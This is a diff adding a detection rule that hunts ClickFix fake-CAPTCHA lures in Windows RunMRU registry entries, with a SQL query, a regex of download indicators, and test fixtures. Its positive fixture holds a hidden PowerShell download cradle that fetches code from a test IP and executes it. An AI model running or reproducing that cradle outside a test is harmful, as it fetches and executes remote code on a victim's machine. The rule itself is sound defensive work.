@@ -1,0 +1,71 @@
+name: clickfix_runmru_cradle
+title: "ClickFix — download cradle typed into the Run dialog (RunMRU)"
+hypothesis: |
+  The ClickFix / fake-CAPTCHA lure asks a victim to paste a command into the
+  Windows Run dialog, and Windows records the typed line under the user's
+  Explorer\RunMRU key. A RunMRU value that carries a URL or a PowerShell/mshta
+  download cradle is that lure landing: ordinary Run-dialog use is a program
+  name or a path, never an http fetch or an encoded command. Writes only on a
+  successful launch, so this is execution, not an attempt.
+mitre_tactics:    ["TA0002"]
+mitre_techniques: ["T1204.004", "T1059.001"]
+playbook:         endpoint
+schedule:         "17 */2 * * *"
+tenants:          ["all"]
+lookback_days:    7
+sql: |
+  SELECT
+    hostname,
+    argMax(user_name, time) AS actor,
+    user_key,
+    min(user_key_basis) AS user_key_basis,
+    reg_key,
+    any(reg_value) AS typed_command,
+    count()   AS hits,
+    {{ provenance }},
+    min(time) AS first_seen,
+    max(time) AS last_seen
+  FROM soc.events_all
+  WHERE tenant_id = '{{ tenant_id }}'
+    AND {{ window }}
+    -- The value is the user's own typed line (Sysmon EID 13 TargetObject/Details); the subkey names
+    -- it as a Run-dialog entry. Read `reg_value` alone, never free text an agent writes elsewhere.
+    AND reg_key ILIKE '%explorer%runmru%'
+    -- A LOLBin/download indicator in the typed line — a URL, an encoded or base64 command, or a
+    -- fetch cradle. A bare program name or a UNC path carries none of these.
+    AND match(lower(reg_value),
+        'https?://|-enc |-encodedcommand|(powershell|pwsh)[^|&]*\\s(-|/|–|—|―)e(c|n(c(o(d(e(d(c(o(m(m(a(n(d)?)?)?)?)?)?)?)?)?)?)?)?)?\\s|frombase64string|downloadstring|invoke-webrequest|invoke-expression|iex[ (]|\\biwr\\b|\\birm\\b|certutil.*-urlcache|bitsadmin.*/transfer|curl .*https?://|mshta +https?://')
+  GROUP BY hostname, user_key, ifNull(user_key, user_name), reg_key
+  HAVING hits >= 1
+severity_expr: "5"
+iris:
+  case_title: "ClickFix Run-dialog cradle — {{ hostname }}/{{ actor }} ({{ tenant_id }})"
+  classification: "Execution"
+fixtures:
+  positive:
+    why: "a PowerShell download cradle typed into the Run dialog — a URL and a fetch, not a program name"
+    event:
+      rule_id: win_eid_13
+      reg_key: 'HKU\S-1-5-21-1-2-3-1104\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU\a'
+      reg_value: "powershell -nop -w hidden -c \"iex (New-Object Net.WebClient).DownloadString('http://198.18.0.9/a')\"\\1"
+  negative:
+    - why: "a plain program name typed into Run is ordinary use — no URL and no cradle"
+      event:
+        rule_id: win_eid_13
+        reg_key: 'HKU\S-1-5-21-1-2-3-1104\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU\a'
+        reg_value: 'notepad\1'
+    - why: "opening mshta from Run with no payload is the benign entry Microsoft's hunting query excludes"
+      event:
+        rule_id: win_eid_13
+        reg_key: 'HKU\S-1-5-21-1-2-3-1104\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU\b'
+        reg_value: 'mshta.exe\1'
+    - why: "mapping a file share from Run is not a download cradle"
+      event:
+        rule_id: win_eid_13
+        reg_key: 'HKU\S-1-5-21-1-2-3-1104\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU\c'
+        reg_value: '\\fileserver\share\1'
+    - why: "a registry write outside RunMRU carrying a URL is not a typed Run-dialog command"
+      event:
+        rule_id: win_eid_13
+        reg_key: 'HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run\Updater'
+        reg_value: 'http://198.18.0.9/a'
